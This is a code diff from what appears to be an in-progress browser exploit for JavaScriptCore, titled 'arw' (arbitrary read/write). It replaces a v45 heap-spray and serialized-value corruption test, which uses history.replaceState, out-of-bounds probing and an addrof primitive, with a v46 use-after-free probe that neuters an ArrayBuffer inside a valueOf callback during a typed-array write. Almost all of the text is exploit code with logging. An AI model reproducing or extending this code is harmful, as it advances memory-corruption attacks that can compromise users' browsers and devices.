@@ -443,74 +443,115 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- SMALL OUTER ARRAY SSV (v45) ---
-    // The butterfly for crafted.length=0x10000 is 512KB (mmap-allocated).
-    // With crafted.length=0x1000, butterfly = 32KB (HEAP-allocated!).
-    // If SSV fires: corrupted length OOB reads ADJACENT HEAP OBJECTS.
-    // Test sizes: 0x1000, 0x2000, 0x4000, 0x8000
+    // --- ARRAYBUFFER NEUTER UAF (v46) ---
+    // SSV is dead on 14.04 (all variants exhausted).
+    // NEW APPROACH: Use-After-Free via ArrayBuffer neutering during valueOf.
+    //
+    // 1. Create AB + TypedArray
+    // 2. ta[0] = {valueOf: function() { neuter(ab); return controlled_value; }}
+    // 3. If JSC doesn't re-check after valueOf, it writes to freed memory -> UAF!
+    //
+    // Test: does postMessage with transfer list neuter the AB?
+    //       does the write succeed after neutering?
 
-    logger.info('fake_addr=0x' + fake_addr.toString(16));
-
-    var sizes = [0x1000, 0x2000, 0x4000, 0x8000];
-
-    for (var szIdx = 0; szIdx < sizes.length; szIdx++) {
-      var sz = sizes[szIdx];
-      var label = 'sz=0x' + sz.toString(16);
-      logger.info('--- ' + label + ' ---');
-      var fired = false;
-
-      for (var att = 0; att < 3; att++) {
-        try {
-          var crafted = new Array(sz);
-          var sprayLen = crafted.length - 3;
-          var spray = new Array(sprayLen);
-          spray[0] = BigInt(1);
-          spray[1] = new ArrayBuffer(0x40000);
-          spray[2] = new ArrayBuffer(0x40000);
-          for (var si = 3; si < sprayLen; si++) spray[si] = {};
-          crafted[0] = spray;
-          crafted[1] = {};
-          crafted[2] = crafted;
-          if (crafted.length >= 7) crafted[crafted.length - 6] = -64000;
-          var ab1u = new Uint32Array(spray[1]);
-          var ab2u = new Uint32Array(spray[2]);
-          for (var j = 0; j < ab1u.length; j += 2) {
-            ab1u[j] = fake_addr.lo; ab1u[j+1] = fake_addr.hi;
-          }
-          ab2u.set(ab1u);
-          history.replaceState(crafted, '');
-          crafted = null; spray = null; ab1u = null; ab2u = null;
-          var c = history.state;
-          history.replaceState(null, '');
-          if (c.length === sz) continue;
-
-          fired = true;
-          logger.info(label + ' FIRED att=' + (att+1) + ' len=0x' + c.length.toString(16) + ' (orig=0x' + sz.toString(16) + ')');
-
-          // Quick OOB probe: check a few indices past original length
-          var oobStart = sz;
-          var oobEnd = Math.min(c.length, sz + 0x100);
-          var oobHits = 0;
-          for (var oi = oobStart; oi < oobEnd; oi++) {
-            if (typeof c[oi] !== 'undefined') oobHits++;
-          }
-          logger.info(label + ' oob[' + oobStart.toString(16) + '..' + oobEnd.toString(16) + ']: ' + oobHits + ' non-undef');
-
-          // Check c[2]
-          var cv = c[2];
-          logger.info(label + ' c[2]=' + typeof cv);
-          if (typeof cv === 'object' && cv !== null) {
-            try { var cva = addrof(cv)[0]; logger.info(label + ' c2addr=0x' + cva.toString(16)); } catch(e3) {}
-          }
-          break;
-        } catch(e) {
-          logger.info(label + ' att ' + (att+1) + ' err: ' + e.message);
-        }
-      }
-      if (!fired) logger.info(label + ': NO FIRE (3 attempts)');
+    // --- Test 1: Does postMessage transfer work? ---
+    logger.info('=== Test 1: postMessage transfer ===');
+    var testAb = new ArrayBuffer(16);
+    logger.info('before: byteLength=' + testAb.byteLength);
+    try {
+      window.postMessage(null, '*', [testAb]);
+      logger.info('after: byteLength=' + testAb.byteLength);
+      logger.info('transfer works=' + (testAb.byteLength === 0));
+    } catch(e) {
+      logger.info('transfer err: ' + e.message);
     }
 
-    throw new Error('v45 small outer array test complete');
+    // --- Test 2: valueOf baseline (no neutering) ---
+    logger.info('=== Test 2: valueOf baseline ===');
+    var ab0 = new ArrayBuffer(64);
+    var ta0 = new Uint32Array(ab0);
+    ta0[0] = 0xAAAAAAAA;
+    var callCount = 0;
+    var evil0 = { valueOf: function() { callCount++; return 0xBBBBBBBB; } };
+    ta0[0] = evil0;
+    logger.info('valueOf called=' + callCount);
+    logger.info('ta0[0]=0x' + (ta0[0] >>> 0).toString(16) + ' (expect BBBBBBBB)');
+
+    // --- Test 3: valueOf + neutering ---
+    logger.info('=== Test 3: valueOf + neuter ===');
+    var ab1 = new ArrayBuffer(256);
+    var ta1 = new Uint32Array(ab1);
+    ta1[0] = 0xDDDDDDDD;
+    logger.info('ta1[0] before=0x' + (ta1[0] >>> 0).toString(16));
+
+    var neutered = false;
+    var evil1 = {
+      valueOf: function() {
+        try {
+          window.postMessage(null, '*', [ab1]);
+          neutered = true;
+        } catch(e2) {
+          logger.info('neuter err: ' + e2.message);
+        }
+        return 0x41414141;
+      }
+    };
+
+    var writeOk = false;
+    var writeErr = '';
+    try {
+      ta1[0] = evil1;
+      writeOk = true;
+    } catch(e3) {
+      writeErr = e3.message;
+    }
+
+    logger.info('neutered=' + neutered);
+    logger.info('ab1.byteLength=' + ab1.byteLength);
+    logger.info('writeOk=' + writeOk);
+    if (writeErr) logger.info('writeErr=' + writeErr);
+
+    // Try to read ta1 after neutering
+    try {
+      var rv = ta1[0];
+      logger.info('ta1[0]=0x' + (rv >>> 0).toString(16));
+      logger.info('ta1.length=' + ta1.length);
+      logger.info('ta1.byteLength=' + ta1.byteLength);
+    } catch(e4) {
+      logger.info('read err: ' + e4.message);
+    }
+
+    // --- Test 4: Try with Worker transfer (if Workers exist) ---
+    logger.info('=== Test 4: Worker availability ===');
+    try {
+      logger.info('Worker=' + (typeof Worker));
+      if (typeof Worker !== 'undefined') {
+        var ab2 = new ArrayBuffer(16);
+        try {
+          var w = new Worker('data:application/javascript,');
+          w.postMessage(null, [ab2]);
+          logger.info('Worker transfer: byteLength=' + ab2.byteLength);
+          w.terminate();
+        } catch(e5) {
+          logger.info('Worker err: ' + e5.message);
+        }
+      }
+    } catch(e6) {
+      logger.info('Worker test err: ' + e6.message);
+    }
+
+    // --- Test 5: MessageChannel transfer ---
+    logger.info('=== Test 5: MC transfer ===');
+    var ab3 = new ArrayBuffer(16);
+    try {
+      var mc = new MessageChannel();
+      mc.port1.postMessage(null, [ab3]);
+      logger.info('MC transfer: byteLength=' + ab3.byteLength);
+    } catch(e7) {
+      logger.info('MC transfer err: ' + e7.message);
+    }
+
+    throw new Error('v46 neuter UAF test complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
